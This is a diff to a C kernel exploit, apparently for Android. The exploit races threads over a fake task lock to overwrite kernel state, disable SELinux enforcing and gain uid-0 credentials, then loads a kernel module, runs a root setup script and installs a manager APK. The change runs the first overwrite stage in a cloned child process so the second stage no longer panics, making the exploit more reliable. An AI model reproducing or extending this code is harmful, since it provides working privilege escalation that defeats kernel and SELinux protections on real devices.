@@ -115,6 +115,7 @@ static uint64_t g_text, g_cur;
 static uint64_t g_pc, g_right, g_lock, g_task;
 static uint64_t g_fake_lock, g_zero_val, g_zero_tgt, g_my_cred;
 static int g_probe;
+static int g_stage_force_lock2;      /* mode 52: r2 runs in the parent after r1 child -> alternate zero region */
 static const char *g_ko_path;        /* modes 51/52: module image to stage */
 static const char *g_sukisu_script;  /* mode 52: uid 0 setup script to run after the load */
 static const char *g_apk_path;       /* mode 52: optional manager APK, installed as uid 0 */
@@ -1373,7 +1374,7 @@ static int run_stage(uint64_t pc, uint64_t right)
      * MUNCH_FAKE_LOCK2_OFF (the same alternation as seldel -> session in
      * main()). Reusing TASK_PI_WAITERS for r2 is what panicked mode 52 at
      * r2 pre-trigger. */
-    g_lock = g_task + ((((nfs - 1) % 2) == 0) ? TASK_PI_WAITERS : MUNCH_FAKE_LOCK2_OFF);
+    g_lock = g_task + ((g_stage_force_lock2 || (((nfs - 1) % 2) != 0)) ? MUNCH_FAKE_LOCK2_OFF : TASK_PI_WAITERS);
 
     pthread_create(&thH, NULL, h_thr, NULL);
     pthread_create(&thT1, NULL, t1_thr, NULL);
@@ -1704,7 +1705,32 @@ int main(int argc, char **argv)
          * current->cred for a non-thread child, so the child has
          * cred == real_cred with uid 0 and can commit_creds/setresuid/exec
          * without tripping BUG_ON(cred != real_cred). */
-        {
+        if (g_probe == 51 || g_probe == 52) {
+            /* Run r1 in its own child process (same split as auto's seldel ->
+             * session path). The in-process r1 left its spinning W and blocked
+             * H_B/T1/T2 threads alive in this process, and r2 then panicked at
+             * pre-trigger. The child exits right after r1, killing its threads. */
+            long p1 = syscall(__NR_clone, SIGCHLD, 0, 0, 0, 0);
+            if (p1 == 0) {
+                mark("r1-child-start");
+                if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
+                    mark("r1-failed"); _exit(3);
+                }
+                mark("r1-done");
+                if (selinux_enforcing() != 0) { mark("r1-noeffect"); _exit(3); }
+                mark("r1-verified");
+                _exit(0);
+            }
+            if (p1 < 0) { mark("r1-fork-failed"); return 3; }
+            {
+                int st1 = 0;
+                syscall(__NR_wait4, p1, &st1, 0, 0);
+                if ((st1 & 0xff) != 0) { mark("r1-child-failed"); return 3; }
+            }
+            if (selinux_enforcing() != 0) { mark("r1-verify-failed"); return 3; }
+            mark("r1-child-ok");
+            g_stage_force_lock2 = 1;
+        } else {
             int attempt, ok = 0;
             for (attempt = 0; attempt < 1 && !ok; attempt++) {
                 mark("r1-start");
